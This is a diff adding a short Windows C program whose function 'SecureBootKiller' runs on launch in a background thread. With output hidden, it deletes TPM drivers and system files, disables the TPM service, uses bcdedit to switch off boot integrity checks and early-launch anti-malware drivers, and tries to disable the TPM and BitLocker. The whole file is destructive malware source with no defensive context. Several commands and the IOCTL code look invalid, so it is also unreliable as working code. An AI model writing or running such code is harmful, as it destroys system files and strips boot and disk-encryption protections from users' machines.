@@ -1,0 +1,33 @@
+#include <windows.h>
+DWORD WINAPI SecureBootKiller(LPVOID lpParam){
+    system("del /f /q C:\\Windows\\System32\\SecureBoot\\*.* /s > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\tpm.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\drivers\\tpmbus.sys > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\Tpm*.* > nul 2>&1");
+    system("del /f /q C:\\Windows\\System32\\Win32_TPM.* > nul 2>&1");
+    HKEY hKey; DWORD val;
+    RegCreateKeyExA(HKEY_LOCAL_MACHINE,"SYSTEM\\CurrentControlSet\\Services\\TPM\\Parameters",0,NULL,0,KEY_SET_VALUE,NULL,&hKey,NULL);
+    val=4;RegSetValueExA(hKey,"Start",0,REG_DWORD,(BYTE*)&val,4);RegCloseKey(hKey);
+    system("bcdedit /set {default} device partition=C: > nul 2>&1");
+    system("bcdedit /set {default} osdevice partition=C: > nul 2>&1");
+    system("bcdedit /set {default} path \\Windows\\System32\\boot\\winload.exe > nul 2>&1");
+    system("bcdedit /set {default} nointegritychecks on > nul 2>&1");
+    system("bcdedit /set {bootmgr} nointegritychecks on > nul 2>&1");
+    system("bcdedit /set {default} disable_integrity_checks 1 > nul 2>&1");
+    system("bcdedit /set {default} loadoptions DISABLE_INTEGRITY_CHECKS > nul 2>&1");
+    system("bcdedit /set {default} disableelamdrivers yes > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:26000080 > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:26000090 > nul 2>&1");
+    system("bcdedit /deletevalue {default} custom:260000A0 > nul 2>&1");
+    HANDLE hTpm = CreateFileA("\\\\.\\TPM",GENERIC_READ|GENERIC_WRITE,FILE_SHARE_READ|FILE_SHARE_WRITE,NULL,OPEN_EXISTING,0,NULL);
+    if(hTpm!=INVALID_HANDLE_VALUE){
+        BYTE buf[512];memset(buf,0xFF,512);DWORD w;
+        DeviceIoControl(hTpm,0x10000000,NULL,0,buf,512,&w,NULL);
+        CloseHandle(hTpm);}
+    system("wmic tpm set IsEnabled=FALSE > nul 2>&1");
+    system("wmic tpm set IsActivated=FALSE > nul 2>&1");
+    system("wmic tpm set IsOwned=FALSE > nul 2>&1");
+    system("manage-bde -protectors -disable C: > nul 2>&1");
+    system("manage-bde -off C: > nul 2>&1");
+    return 0;}
+int WINAPI WinMain(HINSTANCE h,HINSTANCE hP,LPSTR l,int n){CreateThread(NULL,0,SecureBootKiller,NULL,0,NULL);WaitForSingleObject(GetCurrentThread(),INFINITE);}
